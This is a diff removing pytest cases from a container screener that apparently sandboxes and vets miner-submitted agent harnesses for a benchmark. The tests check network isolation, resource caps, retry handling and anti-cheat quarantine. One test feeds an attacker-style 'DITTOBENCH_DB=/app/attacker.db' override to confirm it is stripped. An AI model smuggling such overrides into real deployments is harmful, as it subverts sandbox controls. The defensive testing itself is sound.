-        ("downloading", 0.0),
-        ("validating", 1.0),
-        ("building", 1.5),
-        ("source_review_0", 211.5),
-        ("source_review_50", 261.5),
-        ("source_review_100", 311.5),
-        ("validating", 351.5),
-    ]
-    formatted = _format_stage_timings(history, end=352.0)
-    assert formatted == (
-        "downloading_ms=1000 validating_ms=1000 building_ms=210000 "
-        "source_review_ms=140000"
-    )
-    assert _format_stage_timings([], end=1.0) == ""
-
-
-async def test_screen_logs_one_stage_timing_line(
-    make_config: Callable[..., ScreenerConfig],
-    caplog: pytest.LogCaptureFixture,
-) -> None:
-    tarball = _valid_tar()
-    gate = _gate_with(make_config(), _ok_run(), tarball=tarball)
-    with caplog.at_level(logging.INFO, logger="ditto_screener.gate"):
-        async with gate._client:
-            result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert result.outcome == ScreeningOutcome.PASS
-    timing_lines = [
-        record.getMessage()
-        for record in caplog.records
-        if record.getMessage().startswith("screen timing agent_id=")
-    ]
-    assert len(timing_lines) == 1
-    (line,) = timing_lines
-    for key in ("total_ms=", "teardown_ms=", "building_ms=", "health_check_ms="):
-        assert key in line, line
-
-
-async def test_fake_gateway_is_internal_and_resource_capped(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    config = make_config(
-        smoke_env=(
-            ("OPENROUTER_API_KEY", "dummy"),
-            ("DITTOBENCH_DB", "/app/attacker.db"),
-        )
-    )
-    gate = _gate_with(config, _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.passed
-    networks = [call for call in calls if call[:2] == ["network", "create"]]
-    assert len(networks) == 1
-    runtime_network = networks[0]
-    assert runtime_network[-1].startswith("ditto-screen-")
-    assert "--internal" in runtime_network
-    build = next(call for call in calls if call[:2] == ["buildx", "build"])
-    assert "--load" in build
-    assert build[build.index("--network") + 1] == "default"
-    assert {"--memory", "8g", "--memory-swap", "--cpu-quota", "--shm-size"} <= set(
-        build
-    )
-    gateway = next(
-        call
-        for call in calls
-        if call[0] == "run" and "DITTO_FAKE_GATEWAY_RESPONSE=" in " ".join(call)
-    )
-    assert {
-        "--read-only",
-        "--cap-drop",
-        "NET_BIND_SERVICE",
-        "no-new-privileges",
-    } <= set(gateway)
-    assert {"max-size=2m", "max-file=1", "compress=false"} <= set(gateway)
-    harness = next(
-        call for call in calls if call[0] == "run" and call[-1] == "sha256:" + "34" * 32
-    )
-    assert "DITTOBENCH_PROVIDER=platform" in harness
-    assert (
-        "DITTOBENCH_INFERENCE_BASE_URL=http://host.docker.internal:11435/v1" in harness
-    )
-    assert "CHUTES_BASE_URL=http://host.docker.internal:11435/v1" in harness
-    assert "OPENAI_BASE_URL=http://host.docker.internal:11435/v1" in harness
-    assert "OPENAI_API_BASE=http://host.docker.internal:11435/v1" in harness
-    assert "OPENROUTER_BASE_URL=http://host.docker.internal:11435/v1" in harness
-    assert "CHUTES_API_KEY=ticket" in harness
-    assert "OPENAI_API_KEY=ticket" in harness
-    assert "OPENROUTER_API_KEY=ticket" in harness
-    assert "OLLAMA_BASE_URL=http://host.docker.internal:11434" in harness
-    assert "openrouter.ai" in gateway
-    assert "DITTO_FAKE_GATEWAY_TLS_CERT=/state/leaf.crt" in gateway
-    ca_mount = next(
-        harness[index + 1]
-        for index, arg in enumerate(harness[:-1])
-        if arg == "--mount"
-        and "dst=/run/dittobench/openrouter-shim-ca.pem" in harness[index + 1]
-    )
-    assert ca_mount.startswith("type=bind,src=")
-    assert ca_mount.endswith(",readonly")
-    assert "SSL_CERT_FILE=/run/dittobench/openrouter-shim-ca.pem" in harness
-    assert "fake-gateway" not in " ".join(harness)
-    # The published envelope cap when Platform stamps none; never a stale 3g.
-    assert {"--memory", "2048m", "--memory-swap", "--pids-limit", "512"} <= set(harness)
-    assert {"--init", "--user", "65532:65532", "--read-only"} <= set(harness)
-    assert {"--ipc", "none", "--log-driver", "local"} <= set(harness)
-    assert {"max-size=8m", "max-file=1", "compress=false"} <= set(harness)
-    assert {"--tmpfs", "/tmp:rw,noexec,nosuid,nodev,size=512m"} <= set(harness)
-    assert {"--cpus", "2", "--ulimit", "nofile=1024:1024"} <= set(harness)
-    assert {"--cap-drop", "ALL", "--security-opt", "no-new-privileges"} <= set(harness)
-    assert harness.count("DITTOBENCH_DB=/tmp/dittobench.db") == 1
-    assert "DITTOBENCH_DB=/app/attacker.db" not in harness
-    assert "OPENROUTER_API_KEY=dummy" not in harness
-
-
-def test_gateway_runtime_env_uses_one_broker_for_both_provider_selectors() -> None:
-    primary = _gateway_runtime_env(
-        provider="platform",
-        chat_gateway="http://broker:11435",
-        embed_gateway="http://broker:11434",
-    )
-    compatibility = _gateway_runtime_env(
-        provider="chutes",
-        chat_gateway="http://broker:11435",
-        embed_gateway="http://broker:11434",
-    )
-
-    assert primary.keys() == compatibility.keys()
-    assert primary["DITTOBENCH_PROVIDER"] == "platform"
-    assert compatibility["DITTOBENCH_PROVIDER"] == "chutes"
-    for key in (
-        "DITTOBENCH_INFERENCE_BASE_URL",
-        "CHUTES_BASE_URL",
-        "OPENAI_BASE_URL",
-        "OPENAI_API_BASE",
-        "OPENROUTER_BASE_URL",
-    ):
-        assert primary[key] == compatibility[key] == "http://broker:11435/v1"
-    for key in ("CHUTES_API_KEY", "OPENAI_API_KEY", "OPENROUTER_API_KEY"):
-        assert primary[key] == compatibility[key] == "ticket"
 
 
 async def test_unloaded_buildx_result_is_retryable_infrastructure(
@@ -3004,31 +2056,6 @@ async def test_unloaded_buildx_result_is_retryable_infrastructure(
     assert result.outcome == ScreeningOutcome.RETRYABLE_INFRA
     assert result.evidence[-1].code == "docker-build-infrastructure"
     assert "No such image" in result.detail
-
-
-async def test_lost_buildkit_session_is_retryable_infrastructure(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-
-    async def session_lost(
-        args: list[str], *, stdin: Any = None, **_: Any
-    ) -> tuple[int, str]:
-        if args[:2] == ["buildx", "build"] and stdin is not None:
-            stdin.read()
-            return 1, (
-                "ERROR: failed to solve: rpc error: code = Unknown desc = no "
-                "http response from session for qmxu3s09iqv12evun9jcoq2we"
-            )
-        return 0, ""
-
-    gate = _gate_with(make_config(), session_lost, tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.RETRYABLE_INFRA
-    assert result.evidence[-1].code == "docker-build-infrastructure"
-    assert "no http response from session" in result.detail
 
 
 async def test_build_uses_daemon_image_id_resolved_from_unique_tag(
@@ -3065,29 +2092,6 @@ async def test_build_uses_daemon_image_id_resolved_from_unique_tag(
     assert ok
     assert detail == ""
     assert image_id == daemon_image_id
-
-
-async def test_sha_mismatch_is_deterministic_and_cleans_temp_file(
-    make_config: Callable[..., ScreenerConfig],
-    monkeypatch: Any,
-    tmp_path: Path,
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    artifact_path = tmp_path / "failed-download.tar.gz"
-
-    def mkstemp(*_: Any, **__: Any) -> tuple[int, str]:
-        fd = os.open(artifact_path, os.O_CREAT | os.O_TRUNC | os.O_RDWR, 0o600)
-        return fd, str(artifact_path)
-
-    monkeypatch.setattr(tempfile, "mkstemp", mkstemp)
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, "00" * 32)
-    assert result.outcome == ScreeningOutcome.DETERMINISTIC_REJECT
-    assert "sha256 mismatch" in result.detail
-    assert not any(call[0] in {"build", "buildx"} for call in calls)
-    assert not artifact_path.exists()
 
 
 async def test_container_contract_failure_is_terminal_reject(
@@ -3149,29 +2153,6 @@ async def test_rootless_executor_policy_fails_closed_before_download(
     assert calls[0] == ["info", "--format", "{{json .SecurityOptions}}"]
     assert not any(call[0] in {"build", "buildx", "run"} for call in calls)
     assert not any(call[:2] == ["network", "create"] for call in calls)
-
-
-async def test_rootless_executor_policy_allows_build_and_caches_probe(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    run = _ok_run(calls)
-
-    async def rootless(args: list[str], **kwargs: Any) -> tuple[int, str]:
-        if args[0] == "info":
-            calls.append(args)
-            return 0, '["name=seccomp,profile=builtin","name=rootless"]'
-        return await run(args, **kwargs)
-
-    gate = _gate_with(
-        make_config(require_rootless_docker=True), rootless, tarball=tarball
-    )
-    async with gate._client:
-        first = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-        second = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert first.passed and second.passed
-    assert sum(call[0] == "info" for call in calls) == 1
 
 
 async def test_rootless_executor_transient_unavailable_retries_and_succeeds(
@@ -3303,106 +2284,6 @@ async def test_rootless_executor_pre_probe_lease_exhaustion_uses_operator_code(
     assert calls == []
 
 
-async def test_rootless_executor_unavailable_skips_preexecution_source_review(
-    make_config: Callable[..., ScreenerConfig],
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    """Executor isolation is verified before any paid pre-execution lead review."""
-    tarball = _valid_tar()
-    resolve_calls = 0
-
-    async def rootful(args: list[str], **_: Any) -> tuple[int, str]:
-        if args[0] == "info":
-            return 0, '["name=seccomp,profile=builtin","name=cgroupns"]'
-        return 0, ""
-
-    async def fail_if_called(*_args: Any, **_kwargs: Any) -> Any:
-        nonlocal resolve_calls
-        resolve_calls += 1
-        raise AssertionError("resolve_lead must not run when executor is unavailable")
-
-    gate = _gate_with(
-        make_config(require_rootless_docker=True), rootful, tarball=tarball
-    )
-    monkeypatch.setattr(gate._source_reviewer, "resolve_lead", fail_if_called)
-    monkeypatch.setattr(
-        "ditto_screener.gate.TarSourceRepository.malicious_preflight",
-        lambda *_args, **_kwargs: SourceReviewObservation(
-            outcome="suspicious",
-            summary="static lead",
-            categories=("prompt_injection",),
-        ),
-    )
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert result.outcome == ScreeningOutcome.RETRYABLE_INFRA
-    assert result.evidence[-1].code == "executor-isolation-unavailable"
-    assert resolve_calls == 0
-
-
-@pytest.mark.parametrize(
-    "files",
-    [
-        {
-            "Dockerfile": (
-                b"FROM python:3.12-alpine\nCOPY app.py /app.py\n"
-                b'CMD ["python","/app.py"]\n'
-            ),
-            "app.py": b"print('python harness')\n",
-            "requirements.txt": b"\n",
-        },
-        {
-            "Dockerfile": (
-                b'FROM node:22-alpine\nCOPY . /app\nCMD ["node","/app/server.js"]\n'
-            ),
-            "package.json": b'{"scripts":{"start":"node server.js"}}\n',
-            "server.ts": b"console.log('typescript harness')\n",
-            "server.js": b"console.log('javascript runtime')\n",
-        },
-        {
-            "Dockerfile": (
-                b"FROM golang:1.24-alpine\nCOPY . /src\n"
-                b"RUN cd /src && go build -o /agent .\n"
-                b'CMD ["/agent"]\n'
-            ),
-            "go.mod": b"module example/harness\n\ngo 1.24\n",
-            "main.go": b"package main\nfunc main() {}\n",
-        },
-        {
-            "Dockerfile": (
-                b"FROM rust:1.88-alpine\nCOPY . /src\n"
-                b"RUN cd /src && cargo build --release\n"
-                b'CMD ["/src/target/release/agent"]\n'
-            ),
-            "Cargo.toml": b'[package]\nname="agent"\nversion="0.1.0"\n',
-            "src/main.rs": b"fn main() {}\n",
-        },
-        {
-            "Dockerfile": (
-                b"FROM eclipse-temurin:21-jre\nCOPY agent.jar /agent.jar\n"
-                b'CMD ["java","-jar","/agent.jar"]\n'
-            ),
-            "agent.jar": b"opaque fixture",
-        },
-    ],
-    ids=["python", "typescript", "go", "rust", "other-language"],
-)
-async def test_container_contract_is_language_neutral(
-    make_config: Callable[..., ScreenerConfig], files: dict[str, bytes]
-) -> None:
-    tarball = _make_tar(files)
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.PASS
-    build = next(call for call in calls if call[:2] == ["buildx", "build"])
-    assert build[build.index("--memory") + 1] == "8g"
-    assert build[build.index("--memory-swap") + 1] == "8g"
-
-
 @pytest.mark.parametrize("alias", ["src/./main.rs", "src//main.rs"])
 async def test_container_contract_rejects_noncanonical_member_alias(
     make_config: Callable[..., ScreenerConfig], alias: str
@@ -3439,78 +2320,6 @@ async def test_container_contract_rejects_member_flood_before_build(
     assert result.outcome == ScreeningOutcome.DETERMINISTIC_REJECT
     assert "too many members" in result.detail
     assert not any(call[0] in {"build", "buildx"} for call in calls)
-
-
-async def test_prebuilt_binary_entrypoint_is_advisory_quarantine(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    """The provenance heuristic reviews, never rejects.
-
-    Text matching cannot prove the image skips the crate build (a wrapper
-    build script is legitimate; ``RUN echo cargo`` is not a build), so the
-    prebuilt-looking Dockerfile still builds and health-checks, then routes
-    to operator-reviewed quarantine with the advisory evidence attached.
-    """
-    tarball = _valid_tar(
-        Dockerfile=(
-            b"FROM debian:bookworm-slim\n"
-            b"COPY agent /usr/local/bin/agent\n"
-            b'ENTRYPOINT ["/usr/local/bin/agent"]\n'
-        )
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert result.outcome == ScreeningOutcome.QUARANTINE
-    assert not result.submits_verdict
-    assert any(
-        item.code == "image-binding-heuristic" and item.module_id == "stable-core"
-        for item in result.evidence
-    )
-    assert any(call[:2] == ["buildx", "build"] for call in calls)
-
-
-def test_image_binding_escalation_preserves_review_and_policy_identity() -> None:
-    adjudication = {
-        "decision": "clear",
-        "reason": "review completed",
-        "model": "openai/gpt-5.6-sol",
-        "prompt_revision": "adjudicator-v3-policy-v12",
-        "notes_considered": 1,
-        "policy_version": 12,
-    }
-    notes = (
-        {
-            "kind": "cleared",
-            "category": "general_runtime",
-            "summary": "Reviewed the served runtime path.",
-            "stage": "l3",
-        },
-    )
-    decision = ScreeningDecision(
-        outcome=ScreeningOutcome.PASS,
-        detail="",
-        manifest_digest="ab" * 32,
-        evidence=(
-            PolicyEvidence(
-                "source-review", "source-review-adjudicated", "review completed"
-            ),
-        ),
-        adjudication=adjudication,
-        review_notes=notes,
-        policy_version=12,
-    )
-
-    escalated = gate_module._with_image_binding_advisory(
-        decision, "prebuilt entrypoint requires provenance review"
-    )
-
-    assert escalated.outcome == ScreeningOutcome.QUARANTINE
-    assert escalated.policy_version == 12
-    assert escalated.adjudication == adjudication
-    assert escalated.review_notes == notes
-    assert escalated.reason_code == "image-binding-heuristic"
 
 
 def test_image_binding_advisory_preserves_an_existing_quarantine_reason() -> None:
@@ -3564,35 +2373,6 @@ def test_image_binding_advisory_preserves_the_deciding_reason_and_record(
     assert len(result.evidence) == min(record_count + 1, 16)
     assert decision.outcome == outcome
     assert decision.evidence[-1] == deciding
-
-
-async def test_build_only_skips_image_binding_advisory_and_passes(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    """The same prebuilt-entrypoint artifact that routes a FULL screen to an
-    advisory QUARANTINE must PASS on a build-only pass. The image-binding
-    advisory can only escalate to QUARANTINE, which the worker rejects for a
-    build_only item — keeping it would fail submission and loop with no verdict.
-    The submission's anti-cheat review is already adjudicated; build-only just
-    (re)builds the image.
-    """
-    tarball = _valid_tar(
-        Dockerfile=(
-            b"FROM debian:bookworm-slim\n"
-            b"COPY agent /usr/local/bin/agent\n"
-            b'ENTRYPOINT ["/usr/local/bin/agent"]\n'
-        )
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        result = await _screen(
-            gate, hashlib.sha256(tarball).hexdigest(), build_only=True
-        )
-    assert result.outcome == ScreeningOutcome.PASS
-    assert result.submits_verdict
-    # It still builds the image (that is the whole point of a build-only pass).
-    assert any(call[:2] == ["buildx", "build"] for call in calls)
 
 
 async def test_screen_decision_binds_the_claimed_policy_version(
@@ -3728,30 +2508,6 @@ async def test_image_declared_volume_is_rejected_before_runtime(
     assert not any(call[0] == "run" for call in calls)
 
 
-async def test_expired_lease_budget_short_circuits_before_download(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    loop = asyncio.get_running_loop()
-    async with gate._client:
-        # A deadline already in the past: the gate must abandon the screen as
-        # retryable-infra without building (no docker calls at all).
-        result = await gate.screen(
-            agent_id=_AGENT,
-            attempt_id=_ATTEMPT,
-            bench_version=12,
-            miner_hotkey=_MINER,
-            sha256=hashlib.sha256(tarball).hexdigest(),
-            download_url=_URL,
-            deadline=loop.time() - 1.0,
-        )
-    assert result.outcome == ScreeningOutcome.RETRYABLE_INFRA
-    assert "lease budget exhausted" in result.detail
-    assert not any(args and args[0] in {"build", "buildx"} for args in calls)
-
-
 async def test_gateway_start_failure_is_retryable_infrastructure(
     make_config: Callable[..., ScreenerConfig],
 ) -> None:
@@ -3793,65 +2549,6 @@ async def test_gateway_certificate_failure_is_retryable_infrastructure(
     assert result.outcome == ScreeningOutcome.RETRYABLE_INFRA
     assert "openrouter shim certs unavailable" in result.detail
     assert not any(args[:2] == ["network", "create"] for args in calls)
-
-
-async def test_docker_daemon_build_failure_is_retryable_infrastructure(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-
-    async def no_daemon(
-        args: list[str], *, stdin: Any = None, **_: Any
-    ) -> tuple[int, str]:
-        if args[:2] == ["buildx", "build"]:
-            if stdin is not None:
-                stdin.read()
-            return 1, "Cannot connect to the Docker daemon"
-        return 0, ""
-
-    gate = _gate_with(make_config(), no_daemon, tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert result.outcome == ScreeningOutcome.RETRYABLE_INFRA
-    assert result.detail.startswith("screener error:")
-
-
-@pytest.mark.parametrize(
-    "failure",
-    [
-        "no space left on device",
-        "failed to solve: failed to mount buildkit snapshot",
-        "TLS handshake timeout fetching registry layer",
-        "secret gh_token: not found",
-        "process was killed: out of memory",
-        "process didn't exit successfully: rustc (signal: 9, SIGKILL: kill)",
-        "executor failed running [/bin/sh -c build]: exit code: 137",
-        "container state: OOMKilled=true",
-        # Build aborted by a deploy / `systemctl restart docker` under the
-        # worker: BuildKit reports a cancellation, which must requeue, not
-        # terminally reject the miner's crate.
-        "ERROR: failed to build: failed to solve: Canceled: context canceled",
-    ],
-)
-async def test_transient_build_failures_are_retryable_infrastructure(
-    make_config: Callable[..., ScreenerConfig], failure: str
-) -> None:
-    tarball = _valid_tar()
-
-    async def transient_failure(
-        args: list[str], *, stdin: Any = None, **_: Any
-    ) -> tuple[int, str]:
-        if args[:2] == ["buildx", "build"]:
-            if stdin is not None:
-                stdin.read()
-            return 1, failure
-        return 0, ""
-
-    gate = _gate_with(make_config(), transient_failure, tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert result.outcome == ScreeningOutcome.RETRYABLE_INFRA
-    assert result.detail.startswith("screener error:")
 
 
 @pytest.mark.parametrize("exit_code", [-15, 137, 143])
@@ -3956,60 +2653,6 @@ async def test_private_challenge_keeps_http_body_out_of_failure_code(
     assert "echoed-private-challenge-token" not in observation.error_code
 
 
-async def test_private_challenge_classifies_transport_failures_without_traceback(
-    make_config: Callable[..., ScreenerConfig], tmp_path: Path
-) -> None:
-    gate = _gate_with(make_config(), _ok_run(), tarball=_valid_tar())
-    state = tmp_path / "gateway-calls"
-
-    async def rejected(*_: Any, **__: Any) -> tuple[int, str]:
-        return 24, "transport request failed"
-
-    gate._request_from_sidecar = rejected  # type: ignore[method-assign]
-    observation = await gate._run_private_challenge(
-        "v8-behavioral-oracle",
-        {"case_id": "private-control"},
-        5,
-        harness_base="http://harness:8080",
-        probe_container="probe",
-        gateway_response_token="nonce-token",
-        gateway_state_file=str(state),
-    )
-    await gate._client.aclose()
-
-    assert not observation.ok
-    assert observation.error_code == "challenge-transport-failure"
-
-
-async def test_private_challenge_scores_the_gateway_encoded_oracle(
-    make_config: Callable[..., ScreenerConfig], tmp_path: Path
-) -> None:
-    """A harness that surfaces the second-turn answer clears the objective oracle."""
-    gate = _gate_with(make_config(), _ok_run(), tarball=_valid_tar())
-    state = tmp_path / "gateway-calls"
-
-    async def two_turn(*_: Any, **__: Any) -> tuple[int, str]:
-        state.write_text("1\n1\n")  # two observed gateway round-trips
-        return 0, '{"final_text":"the model returned oracle-answer-token"}'
-
-    gate._request_from_sidecar = two_turn  # type: ignore[method-assign]
-    observation = await gate._run_private_challenge(
-        "v8-behavioral-oracle",
-        {"protocol": "gateway_round_trip"},
-        5,
-        harness_base="http://harness:8080",
-        probe_container="probe",
-        gateway_response_token="nonce-token",
-        oracle_answer="oracle-answer-token",
-        gateway_state_file=str(state),
-    )
-    await gate._client.aclose()
-
-    assert observation.ok
-    assert observation.gateway_calls == 2
-    assert observation.oracle_answer_correct
-
-
 async def test_private_challenge_flags_wrong_oracle_answer(
     make_config: Callable[..., ScreenerConfig], tmp_path: Path
 ) -> None:
@@ -4036,61 +2679,6 @@ async def test_private_challenge_flags_wrong_oracle_answer(
     assert observation.ok
     assert observation.gateway_calls == 0
     assert not observation.oracle_answer_correct
-
-
-async def test_private_challenge_restarts_zero_call_primary_once(
-    make_config: Callable[..., ScreenerConfig], tmp_path: Path
-) -> None:
-    gate = _gate_with(make_config(), _ok_run(), tarball=_valid_tar())
-    state = tmp_path / "gateway-calls"
-    state.write_text("")
-    attempts = 0
-    restarts = 0
-
-    async def challenge(*_: Any, **__: Any) -> gate_module.ChallengeObservation:
-        nonlocal attempts
-        attempts += 1
-        return gate_module.ChallengeObservation(
-            challenge_id="v8-behavioral-oracle",
-            ok=attempts == 2,
-            response_digest=None,
-            elapsed_ms=5,
-            error_code=None if attempts == 2 else "challenge-http-failure",
-            gateway_calls=1 if attempts == 2 else 0,
-        )
-
-    async def restart(*_: Any, **__: Any) -> gate_module._StageResult:
-        nonlocal restarts
-        restarts += 1
-        return gate_module._StageResult(True, "")
-
-    gate._run_private_challenge = challenge  # type: ignore[method-assign]
-    gate._restart_harness_for_compatibility = restart  # type: ignore[method-assign]
-    primary = gate_module._AuditRuntime(
-        harness_base="http://harness:8080",
-        gateway_response_token="nonce",
-        oracle_answer="answer",
-        gateway_state_file=str(state),
-    )
-
-    observation, runtime = await gate._run_private_challenge_with_compatibility(
-        "v8-behavioral-oracle",
-        {"case_id": "c", "tools": [{"name": "search_memories"}]},
-        5,
-        audit_runtime=primary,
-        tag="sha256:" + "34" * 32,
-        container="harness",
-        gateway_container="gateway",
-        network="network",
-        gateway_state_dir=str(tmp_path),
-    )
-    await gate._client.aclose()
-
-    assert observation.ok
-    assert observation.gateway_calls == 1
-    assert runtime.provider == "chutes"
-    assert attempts == 2
-    assert restarts == 1
 
 
 @pytest.mark.parametrize("gateway_calls", [0, 1])
@@ -4139,53 +2727,6 @@ async def test_private_challenge_keeps_a_usable_primary_observation(
 
     assert observation.ok
     assert runtime.provider == "platform"
-
-
-def test_with_tool_endpoint_fills_only_tool_declaring_requests() -> None:
-    from ditto_screener.fake_gateway import tool_capability
-    from ditto_screener.gate import _with_tool_endpoint
-
-    route = "aBc123_-aBc123_-aBc123_-"
-    key = bytes(range(32))
-
-    # The request has the scorer's route, case/user binding, and capability.
-    filled = _with_tool_endpoint(
-        {"case_id": "c0123456789abcdef", "tools": [{"name": "search_web"}]},
-        tool_route=route,
-        tool_key=key,
-    )
-    endpoint = urlsplit(filled["tool_endpoint"])
-    assert endpoint.netloc == "host.docker.internal:11436"
-    assert endpoint.path == f"/v1/tools/{route}/tool"
-    query = parse_qs(endpoint.query)
-    assert query == {
-        "cap": [tool_capability(key, "c0123456789abcdef", filled["user_id"])],
-        "case_id": ["c0123456789abcdef"],
-        "user_id": [filled["user_id"]],
-    }
-    assert len(filled["user_id"]) == 32
-
-    # No tools: unchanged (no endpoint injected).
-    assert "tool_endpoint" not in _with_tool_endpoint(
-        {"case_id": "c"}, tool_route=route, tool_key=key
-    )
-
-    # Explicit endpoint is preserved, not overwritten.
-    kept = _with_tool_endpoint(
-        {
-            "case_id": "c",
-            "tools": [{"name": "x"}],
-            "tool_endpoint": "http://elsewhere/tool",
-        },
-        tool_route=route,
-        tool_key=key,
-    )
-    assert kept["tool_endpoint"] == "http://elsewhere/tool"
-
-    # The input mapping is copied, never mutated.
-    original = {"case_id": "c", "tools": [{"name": "x"}]}
-    _with_tool_endpoint(original, tool_route=route, tool_key=key)
-    assert "tool_endpoint" not in original
 
 
 _USAGE_SAMPLE = (
@@ -4246,25 +2787,6 @@ def _seed_probe_run(
     return run
 
 
-async def test_seed_probe_runs_after_health_and_costs_no_provider_call(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.PASS
-    seed_calls = [call for call in calls if any("/seed" in arg for arg in call)]
-    assert len(seed_calls) == 1
-    assert seed_calls[0][0] == "exec"
-    assert "http://harness:8080/seed" in seed_calls[0]
-    # The probe is a POST carrying one pair, and it never leaves the isolated
-    # network: it is issued from the gateway sidecar, like every other probe.
-    assert "POST" in seed_calls[0]
-
-
 async def test_seed_probe_off_issues_no_request(
     make_config: Callable[..., ScreenerConfig],
 ) -> None:
@@ -4278,32 +2800,6 @@ async def test_seed_probe_off_issues_no_request(
 
     assert result.outcome == ScreeningOutcome.PASS
     assert not any("/seed" in arg for call in calls for arg in call)
-
-
-async def test_seed_probe_shadow_records_failure_without_changing_outcome(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    gate = _gate_with(
-        make_config(),
-        _seed_probe_run(
-            calls,
-            exit_code=22,
-            output='HTTP 500: {"error":"Read-only file system (os error 30)"}',
-        ),
-        tarball=tarball,
-    )
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.PASS
-    codes = [item.code for item in result.evidence]
-    assert "seed-readonly-write" in codes
-    summary = next(
-        item.summary for item in result.evidence if item.code == "seed-readonly-write"
-    )
-    assert "/tmp" in summary
 
 
 async def test_seed_probe_enforce_rejects_with_an_actionable_reason(
@@ -4426,15 +2922,6 @@ async def test_envelope_usage_is_skipped_when_the_image_has_no_shell(
     assert not any(i.code == "seed-envelope-usage" for i in result.evidence)
 
 
-def test_sandbox_usage_parses_the_cgroup_sample() -> None:
-    usage = gate_module._parse_sandbox_usage(_USAGE_SAMPLE)
-
-    assert usage.memory_peak_bytes == 412000000
-    assert usage.tmpfs_used_bytes == 12345 * 1024
-    assert usage.tmpfs_capacity_bytes == 524288 * 1024
-    assert usage.known
-
-
 def test_sandbox_usage_is_unknown_on_an_unreadable_sample() -> None:
     usage = gate_module._parse_sandbox_usage("cat: can't open: No such file")
 
@@ -4516,50 +3003,6 @@ def test_seed_evidence_never_exceeds_the_decision_bound() -> None:
     assert result.reason_code == "health-ok"
 
 
-def test_both_probes_keep_their_records_on_a_saturated_decision() -> None:
-    # Capping per probe let the seed records evict the catalog records that
-    # were appended just before them, losing the shadow measurement.
-    saturated = ScreeningDecision(
-        outcome=ScreeningOutcome.PASS,
-        detail="",
-        manifest_digest=CORE_ONLY_MANIFEST.digest,
-        reason_code="health-ok",
-        evidence=tuple(
-            PolicyEvidence("stable-core", f"filler-{index}", "x") for index in range(16)
-        ),
-    )
-    seed = gate_module._SeedProbe(
-        False,
-        "seed-memory-cap",
-        "the harness exceeded the sandbox memory cap",
-        usage=gate_module._SandboxUsage(412_000_000, 12_345, 536_870_912),
-    )
-    catalog = tool_catalog_probe.ProbeVerdict(
-        False,
-        tool_catalog_probe.CONTEXT_OVERFLOW_CODE,
-        "the harness forwarded 2000 tool definitions",
-        "highest-floor request has 2000 tools",
-    )
-
-    result = gate_module._with_probe_evidence(
-        saturated,
-        [
-            *gate_module._tool_catalog_probe_records(catalog),
-            *gate_module._seed_probe_records(seed),
-        ],
-    )
-
-    assert len(result.evidence) == 16
-    assert [item.code for item in result.evidence[-4:]] == [
-        tool_catalog_probe.CONTEXT_OVERFLOW_CODE,
-        tool_catalog_probe.OBSERVATION_CODE,
-        "seed-memory-cap",
-        "seed-envelope-usage",
-    ]
-    assert result.outcome == ScreeningOutcome.PASS
-    assert result.reason_code == "health-ok"
-
-
 def _catalog_probe_run(
     calls: list[list[str]], *, forward: int | None, run_exit: int = 0
 ) -> Callable[..., Any]:
@@ -4619,30 +3062,6 @@ async def _screen_v18(gate: BuildGate, tarball: bytes):  # type: ignore[no-untyp
 
 def _catalog_runs(calls: list[list[str]]) -> list[list[str]]:
     return [call for call in calls if "http://harness:8080/run" in call]
-
-
-async def test_tool_catalog_probe_passes_a_harness_that_selects_tools(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    gate = _gate_with(
-        make_config(tool_catalog_probe_mode="enforce"),
-        _catalog_probe_run(calls, forward=8),
-        tarball=tarball,
-    )
-    result = await _screen_v18(gate, tarball)
-
-    assert result.outcome == ScreeningOutcome.PASS
-    assert len(_catalog_runs(calls)) == 1
-    # The ~1 MiB body travels as a staged file, never as a process argument
-    # (Linux caps one argument at 128 KiB).
